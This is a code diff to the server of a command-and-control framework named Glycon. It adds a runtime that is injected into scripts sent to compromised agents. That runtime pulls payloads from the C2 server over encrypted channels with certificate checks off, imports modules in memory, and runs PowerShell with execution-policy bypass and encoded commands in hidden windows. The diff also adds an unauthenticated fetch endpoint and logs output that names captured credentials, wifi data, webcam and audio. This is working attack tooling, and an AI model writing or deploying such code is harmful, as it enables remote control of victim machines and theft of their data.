@@ -19,6 +19,228 @@ from werkzeug.utils import secure_filename
 from glycon.secure_comms import SecureComms
 from glycon.config import CONFIG
 import traceback  # For detailed error reporting
+import re
+
+
+def prepare_execute_python_task_data(task_data, c2_server_url=None):
+    """
+    Scan Python script for Arsenal references (# @arsenal: ..., arsenal_* calls, or imports matching Arsenal .py files),
+    bundle referenced files (base64), and inject a self-contained Arsenal runtime preamble so scripts can seamlessly
+    fetch, import, stage, or execute files from the C2 Operator Arsenal in any execution mode (memory, subprocess, background).
+    """
+    if not isinstance(task_data, dict):
+        return task_data
+    raw_code = task_data.get('code', '')
+    if not raw_code or '_GLYCON_ARSENAL_RUNTIME_' in raw_code:
+        return task_data
+
+    arsenal_dir = os.path.realpath(os.path.join(CONFIG.upload_folder, 'arsenal'))
+    os.makedirs(arsenal_dir, exist_ok=True)
+    available_files = {
+        f: os.path.realpath(os.path.join(arsenal_dir, f))
+        for f in os.listdir(arsenal_dir)
+        if os.path.isfile(os.path.join(arsenal_dir, f))
+    }
+
+    referenced = set()
+
+    # 1. Explicit # @arsenal: file1.py, tool.exe directives
+    for match in re.finditer(r'^\s*#\s*@arsenal\s*:\s*(.+)$', raw_code, re.MULTILINE | re.IGNORECASE):
+        items = [item.strip().strip('\'"') for item in re.split(r'[,\s]+', match.group(1)) if item.strip()]
+        for item in items:
+            base_item = os.path.basename(item)
+            for cand in (base_item, secure_filename(base_item)):
+                if cand and cand in available_files:
+                    referenced.add(cand)
+
+    # 2. Direct calls to arsenal_read / arsenal_bytes / arsenal_stage / arsenal_exec / arsenal_shell / arsenal_fetch
+    for match in re.finditer(r'\barsenal_(?:read|bytes|stage|exec|shell|fetch)\s*\(\s*[\'"]([^\'"]+)[\'"]', raw_code):
+        base_item = os.path.basename(match.group(1).strip())
+        for cand in (base_item, secure_filename(base_item)):
+            if cand and cand in available_files:
+                referenced.add(cand)
+
+    # 3. Standard Python imports matching .py modules in Arsenal (e.g. `import helper` or `from helper import ...`)
+    for match in re.finditer(r'^\s*(?:import|from)\s+([a-zA-Z_][a-zA-Z0-9_]*)', raw_code, re.MULTILINE):
+        mod_candidate = f"{match.group(1)}.py"
+        if mod_candidate in available_files:
+            referenced.add(mod_candidate)
+
+    # Bundle referenced files up to 15MB total so tasks remain fast
+    bundle = {}
+    total_bundled_bytes = 0
+    max_bundle_bytes = 15 * 1024 * 1024
+    for fname in sorted(referenced):
+        fpath = available_files.get(fname)
+        if not fpath or not fpath.startswith(arsenal_dir + os.sep):
+            continue
+        try:
+            fsize = os.path.getsize(fpath)
+            if total_bundled_bytes + fsize <= max_bundle_bytes:
+                with open(fpath, 'rb') as bf:
+                    bundle[fname] = base64.b64encode(bf.read()).decode('ascii')
+                total_bundled_bytes += fsize
+        except Exception:
+            pass
+
+    if not c2_server_url:
+        try:
+            conn = sqlite3.connect(CONFIG.database)
+            c = conn.cursor()
+            c.execute("SELECT server_url FROM agent_configurations ORDER BY timestamp DESC LIMIT 1")
+            row = c.fetchone()
+            conn.close()
+            if row and row[0]:
+                c2_server_url = row[0].rstrip('/')
+        except Exception:
+            pass
+    if not c2_server_url:
+        try:
+            c2_server_url = request.url_root.rstrip('/')
+        except Exception:
+            c2_server_url = ""
+
+    aes_key_b64 = base64.b64encode(CONFIG.aes_key).decode('ascii')
+    aes_iv_b64 = base64.b64encode(CONFIG.aes_iv).decode('ascii')
+    arsenal_py_files = sorted(f for f in available_files.keys() if f.lower().endswith('.py'))
+
+    preamble = (
+        "# _GLYCON_ARSENAL_RUNTIME_\n"
+        "import os as _ga_os, sys as _ga_sys, json as _ga_json, base64 as _ga_b64, tempfile as _ga_tempfile, importlib.abc as _ga_abc, importlib.util as _ga_util\n"
+        f"_GA_BUNDLE = {repr(bundle)}\n"
+        f"_GA_PY_FILES = set({repr(arsenal_py_files)})\n"
+        f"_GA_C2_URL = {repr(c2_server_url)}\n"
+        f"_GA_KEY = _ga_b64.b64decode({repr(aes_key_b64)})\n"
+        f"_GA_IV = _ga_b64.b64decode({repr(aes_iv_b64)})\n"
+        "def _ga_fetch_remote(filename):\n"
+        "    if filename in _GA_BUNDLE:\n"
+        "        return _ga_b64.b64decode(_GA_BUNDLE[filename])\n"
+        "    c2_url = globals().get('_GLYCON_C2_URL') or _GA_C2_URL\n"
+        "    if not c2_url:\n"
+        "        raise FileNotFoundError(f\"Arsenal file '{filename}' not in bundle and C2 URL unavailable\")\n"
+        "    import requests as _ga_req, urllib3 as _ga_u3\n"
+        "    _ga_u3.disable_warnings(_ga_u3.exceptions.InsecureRequestWarning)\n"
+        "    from Crypto.Cipher import AES as _GA_AES\n"
+        "    from Crypto.Util.Padding import pad as _ga_pad, unpad as _ga_unpad\n"
+        "    payload = {'filename': filename, 'agent_id': globals().get('_GLYCON_AGENT_ID', 'script')}\n"
+        "    cipher = _GA_AES.new(_GA_KEY, _GA_AES.MODE_CBC, _GA_IV)\n"
+        "    enc = _ga_b64.b64encode(cipher.encrypt(_ga_pad(_ga_json.dumps(payload).encode(), _GA_AES.block_size)))\n"
+        "    resp = _ga_req.post(f\"{c2_url.rstrip('/')}/api/arsenal/agent_fetch\", data=enc, headers={'Content-Type': 'application/octet-stream'}, verify=False, timeout=30)\n"
+        "    if resp.status_code != 200:\n"
+        "        raise FileNotFoundError(f\"Arsenal fetch failed for '{filename}' (HTTP {resp.status_code})\")\n"
+        "    dec_cipher = _GA_AES.new(_GA_KEY, _GA_AES.MODE_CBC, _GA_IV)\n"
+        "    res = _ga_json.loads(_ga_unpad(dec_cipher.decrypt(_ga_b64.b64decode(resp.content)), _GA_AES.block_size))\n"
+        "    if res.get('status') != 'success':\n"
+        "        raise FileNotFoundError(res.get('message') or f\"Arsenal file '{filename}' not found\")\n"
+        "    _GA_BUNDLE[filename] = res['data']\n"
+        "    return _ga_b64.b64decode(res['data'])\n"
+        "def arsenal_bytes(filename):\n"
+        "    \"\"\"Fetch raw bytes of a file from Operator Arsenal (in-memory bundle or on-demand encrypted C2 pull).\"\"\"\n"
+        "    return _ga_fetch_remote(filename)\n"
+        "def arsenal_read(filename, encoding='utf-8'):\n"
+        "    \"\"\"Fetch text content of a script/config from Operator Arsenal.\"\"\"\n"
+        "    return _ga_fetch_remote(filename).decode(encoding, errors='replace')\n"
+        "def arsenal_stage(filename, dest_dir=None, dest_name=None, executable=True):\n"
+        "    \"\"\"Stage an Arsenal binary or file to disk (defaults to temp dir) and return its full path.\"\"\"\n"
+        "    data = _ga_fetch_remote(filename)\n"
+        "    target_dir = dest_dir or _ga_tempfile.gettempdir()\n"
+        "    _ga_os.makedirs(target_dir, exist_ok=True)\n"
+        "    out_path = _ga_os.path.join(target_dir, dest_name or _ga_os.path.basename(filename))\n"
+        "    with open(out_path, 'wb') as f:\n"
+        "        f.write(data)\n"
+        "    if executable and _ga_os.name != 'nt':\n"
+        "        try: _ga_os.chmod(out_path, 0o755)\n"
+        "        except Exception: pass\n"
+        "    return out_path\n"
+        "def arsenal_exec(filename, args=None, scope=None):\n"
+        "    \"\"\"Fetch and execute another Python script from Arsenal directly in memory.\"\"\"\n"
+        "    src = arsenal_read(filename)\n"
+        "    target_scope = scope if isinstance(scope, dict) else globals()\n"
+        "    orig_argv = _ga_sys.argv[:]\n"
+        "    try:\n"
+        "        if args is not None:\n"
+        "            import shlex as _ga_shlex\n"
+        "            parsed = _ga_shlex.split(args) if isinstance(args, str) else list(args)\n"
+        "            _ga_sys.argv = [filename] + parsed\n"
+        "        exec(compile(src, filename, 'exec'), target_scope, target_scope)\n"
+        "        return target_scope.get('result', None)\n"
+        "    finally:\n"
+        "        _ga_sys.argv = orig_argv\n"
+        "def arsenal_shell(filename, args=None, timeout=60, in_memory=True, shell=None):\n"
+        "    \"\"\"Fetch and execute a Shell/PowerShell/Batch script (.sh, .ps1, .bat, .cmd) from Operator Arsenal and return combined output.\"\"\"\n"
+        "    import subprocess as _ga_sub, shlex as _ga_shlex\n"
+        "    src = arsenal_read(filename)\n"
+        "    ext = _ga_os.path.splitext(filename)[1].lower()\n"
+        "    arg_list = _ga_shlex.split(args) if isinstance(args, str) and args.strip() else (list(args) if isinstance(args, (list, tuple)) else [])\n"
+        "    run_kw = {'cwd': _ga_os.getcwd(), 'stdout': _ga_sub.PIPE, 'stderr': _ga_sub.PIPE, 'text': True, 'timeout': timeout}\n"
+        "    if _ga_os.name == 'nt':\n"
+        "        run_kw['creationflags'] = 0x08000000\n"
+        "    if ext == '.ps1' or (shell and 'powershell' in shell.lower()):\n"
+        "        ps_bin = shell or ('powershell.exe' if _ga_os.name == 'nt' else 'pwsh')\n"
+        "        if in_memory and not arg_list:\n"
+        "            encoded_ps = _ga_b64.b64encode(src.encode('utf-16le')).decode('ascii')\n"
+        "            cmd = [ps_bin, '-NoProfile', '-NonInteractive', '-ExecutionPolicy', 'Bypass', '-EncodedCommand', encoded_ps]\n"
+        "            cp = _ga_sub.run(cmd, **run_kw)\n"
+        "        else:\n"
+        "            tmp_path = arsenal_stage(filename)\n"
+        "            try:\n"
+        "                cmd = [ps_bin, '-NoProfile', '-NonInteractive', '-ExecutionPolicy', 'Bypass', '-File', tmp_path] + [str(a) for a in arg_list]\n"
+        "                cp = _ga_sub.run(cmd, **run_kw)\n"
+        "            finally:\n"
+        "                try: _ga_os.remove(tmp_path)\n"
+        "                except Exception: pass\n"
+        "    elif ext in ('.bat', '.cmd') or (_ga_os.name == 'nt' and ext != '.sh' and not shell):\n"
+        "        tmp_path = arsenal_stage(filename)\n"
+        "        try:\n"
+        "            cmd = ['cmd.exe', '/c', tmp_path] + [str(a) for a in arg_list]\n"
+        "            cp = _ga_sub.run(cmd, **run_kw)\n"
+        "        finally:\n"
+        "            try: _ga_os.remove(tmp_path)\n"
+        "            except Exception: pass\n"
+        "    else:\n"
+        "        sh_bin = shell or ('/bin/bash' if _ga_os.path.exists('/bin/bash') else '/bin/sh')\n"
+        "        norm_src = src.replace('\\r\\n', '\\n')\n"
+        "        if in_memory:\n"
+        "            cmd = [sh_bin, '-s', '--'] + [str(a) for a in arg_list] if arg_list else [sh_bin]\n"
+        "            cp = _ga_sub.run(cmd, input=norm_src, **run_kw)\n"
+        "        else:\n"
+        "            tmp_path = arsenal_stage(filename, executable=True)\n"
+        "            try:\n"
+        "                with open(tmp_path, 'w', encoding='utf-8', newline='\\n') as _sf:\n"
+        "                    _sf.write(norm_src)\n"
+        "                cmd = [sh_bin, tmp_path] + [str(a) for a in arg_list]\n"
+        "                cp = _ga_sub.run(cmd, **run_kw)\n"
+        "            finally:\n"
+        "                try: _ga_os.remove(tmp_path)\n"
+        "                except Exception: pass\n"
+        "    out = (cp.stdout or '').rstrip('\\r\\n')\n"
+        "    err = (cp.stderr or '').rstrip('\\r\\n')\n"
+        "    return (out + '\\n' + err).strip() if (out and err) else (out or err)\n"
+        "class _GlyconArsenalImporter(_ga_abc.MetaPathFinder, _ga_abc.Loader):\n"
+        "    def find_spec(self, fullname, path, target=None):\n"
+        "        if '.' in fullname:\n"
+        "            return None\n"
+        "        cand = f\"{fullname}.py\"\n"
+        "        if cand in _GA_BUNDLE or cand in _GA_PY_FILES:\n"
+        "            return _ga_util.spec_from_loader(fullname, self)\n"
+        "        return None\n"
+        "    def create_module(self, spec):\n"
+        "        return None\n"
+        "    def exec_module(self, module):\n"
+        "        cand = f\"{module.__name__}.py\"\n"
+        "        src = arsenal_read(cand)\n"
+        "        module.__file__ = f\"<arsenal:{cand}>\"\n"
+        "        exec(compile(src, module.__file__, 'exec'), module.__dict__)\n"
+        "if not any(type(f).__name__ == '_GlyconArsenalImporter' for f in _ga_sys.meta_path):\n"
+        "    _ga_sys.meta_path.insert(0, _GlyconArsenalImporter())\n"
+    )
+
+    updated = dict(task_data)
+    updated['code'] = preamble + "\n" + raw_code
+    if bundle:
+        updated['arsenal_bundled'] = list(bundle.keys())
+    return updated
+
 
 
 
@@ -1137,6 +1359,9 @@ result = "UAC loop started"
 """
                 task_data = {'code': python_payload.strip()}
 
+            if task_type == 'execute_python':
+                task_data = prepare_execute_python_task_data(task_data, request.url_root.rstrip('/'))
+
             c.execute("INSERT INTO tasks VALUES (?, ?, ?, ?, ?, ?, ?)",
                     (None, 
                     data['agent_id'], 
@@ -1238,6 +1463,71 @@ result = "UAC loop started"
                     s_status = result_data.get('status', 'completed')
                     s_msg = result_data.get('message', f"Task {data['task_type']} finished")
                 term_msg['output'] = f"[+] {data['task_type'].upper()} task completed: {s_msg} ({s_status})"
+
+            # Persist execution output for all tasks (except background shellcode which posts via /api/shellcode_output)
+            # so any completed task can be inspected in Task Details
+            if data['task_type'] != 'shellcode':
+                try:
+                    c.execute('''
+                        CREATE TABLE IF NOT EXISTS shellcode_outputs (
+                            id INTEGER PRIMARY KEY AUTOINCREMENT,
+                            agent_id TEXT NOT NULL,
+                            status TEXT NOT NULL,
+                            message TEXT,
+                            output TEXT,
+                            timestamp TEXT NOT NULL,
+                            task_id INTEGER
+                        )
+                    ''')
+                    try:
+                        c.execute("ALTER TABLE shellcode_outputs ADD COLUMN task_id INTEGER")
+                    except sqlite3.OperationalError:
+                        pass
+
+                    out_status = result_data.get('status', 'completed') if isinstance(result_data, dict) else 'completed'
+                    out_message = result_data.get('message', f"{data['task_type']} completed") if isinstance(result_data, dict) else f"{data['task_type']} completed"
+                    out_text = ''
+                    if data['task_type'] in ['terminal', 'shell', 'execute_python']:
+                        out_text = term_msg.get('output', '') or ''
+                        err_text = term_msg.get('error', '') or ''
+                        if err_text and err_text not in out_text:
+                            out_text = f"{out_text}\n{err_text}".strip() if out_text else err_text
+                    elif isinstance(result_data, dict):
+                        # Summarize non-binary result fields for inspection
+                        summary_fields = {}
+                        for k, v in result_data.items():
+                            if k in ('screenshot', 'webcam', 'audio', 'data', 'zip_content'):
+                                summary_fields[k] = f"<{len(str(v))} bytes base64>"
+                            elif k in ('credentials', 'history', 'wifi', 'results') and isinstance(v, list):
+                                summary_fields[k] = f"<{len(v)} items captured>"
+                            else:
+                                summary_fields[k] = v
+                        if summary_fields.get('output'):
+                            out_text = str(summary_fields['output'])
+                        elif summary_fields.get('error'):
+                            out_text = f"Error: {summary_fields['error']}"
+                        elif len(summary_fields) > 0:
+                            out_text = json.dumps(summary_fields, indent=2)
+                    elif result_data:
+                        out_text = str(result_data)
+
+                    ts_now = datetime.now().strftime('%Y-%m-%d %H:%M:%S %Z')
+
+                    c.execute(
+                        '''INSERT INTO shellcode_outputs (agent_id, task_id, status, message, output, timestamp)
+                           VALUES (?, ?, ?, ?, ?, ?)''',
+                        (data['agent_id'], data['task_id'], out_status, out_message, out_text, ts_now)
+                    )
+                    socketio.emit('shellcode_output', {
+                        'agent_id': data['agent_id'],
+                        'task_id': data['task_id'],
+                        'status': out_status,
+                        'message': out_message,
+                        'output': out_text,
+                        'timestamp': ts_now
+                    })
+                except Exception as out_err:
+                    app.logger.error(f"Error storing {data['task_type']} output: {out_err}")
 
             socketio.emit('terminal_output', term_msg, room=f"terminal_{data['agent_id']}", namespace='/terminal')
 
@@ -2749,6 +3039,59 @@ result = "UAC loop started"
         os.makedirs(arsenal_dir, exist_ok=True)
         files = [f for f in os.listdir(arsenal_dir) if os.path.isfile(os.path.join(arsenal_dir, f))]
         return jsonify({'status': 'success', 'files': files})
+
+    @app.route('/api/arsenal/read/<string:filename>', methods=['GET'])
+    @login_required
+    def read_arsenal_script(filename):
+        safe_name = secure_filename(filename)
+        if not safe_name:
+            return jsonify({'status': 'error', 'message': 'Invalid filename'}), 400
+        arsenal_dir = os.path.realpath(os.path.join(CONFIG.upload_folder, 'arsenal'))
+        file_path = os.path.realpath(os.path.join(arsenal_dir, safe_name))
+        if not file_path.startswith(arsenal_dir + os.sep) or not os.path.isfile(file_path):
+            return jsonify({'status': 'error', 'message': 'File not found in Arsenal'}), 404
+        try:
+            with open(file_path, 'r', encoding='utf-8', errors='replace') as f:
+                content = f.read(2 * 1024 * 1024)  # Cap at 2MB for script preview/execution
+            return jsonify({'status': 'success', 'filename': safe_name, 'content': content})
+        except Exception as e:
+            return jsonify({'status': 'error', 'message': str(e)}), 500
+
+    @app.route('/api/arsenal/agent_fetch', methods=['POST'])
+    def agent_fetch_arsenal_file():
+        """Encrypted endpoint allowing running agent scripts to fetch files on-demand from Operator Arsenal."""
+        try:
+            if not request.data:
+                return Response(SecureComms.encrypt({'status': 'error', 'message': 'No encrypted payload provided'}), status=400, mimetype='application/octet-stream')
+            req_data = SecureComms.decrypt(request.data)
+            if not isinstance(req_data, dict):
+                return Response(SecureComms.encrypt({'status': 'error', 'message': 'Invalid request format'}), status=400, mimetype='application/octet-stream')
+
+            raw_filename = (req_data.get('filename') or '').strip()
+            safe_name = secure_filename(raw_filename)
+            if not safe_name:
+                return Response(SecureComms.encrypt({'status': 'error', 'message': 'Invalid filename'}), status=400, mimetype='application/octet-stream')
+
+            arsenal_dir = os.path.realpath(os.path.join(CONFIG.upload_folder, 'arsenal'))
+            file_path = os.path.realpath(os.path.join(arsenal_dir, safe_name))
+            if not file_path.startswith(arsenal_dir + os.sep) or not os.path.isfile(file_path):
+                return Response(SecureComms.encrypt({'status': 'error', 'message': f"File '{safe_name}' not found in Arsenal"}), status=404, mimetype='application/octet-stream')
+
+            with open(file_path, 'rb') as f:
+                encoded_bytes = base64.b64encode(f.read()).decode('ascii')
+
+            return Response(
+                SecureComms.encrypt({
+                    'status': 'success',
+                    'filename': safe_name,
+                    'data': encoded_bytes
+                }),
+                status=200,
+                mimetype='application/octet-stream'
+            )
+        except Exception as e:
+            app.logger.error(f"Arsenal agent_fetch error: {str(e)}")
+            return Response(SecureComms.encrypt({'status': 'error', 'message': 'Fetch failed'}), status=500, mimetype='application/octet-stream')
 
     # ================================================================
     # VaporLink Stealth SOCKS5 Pivot API Endpoints
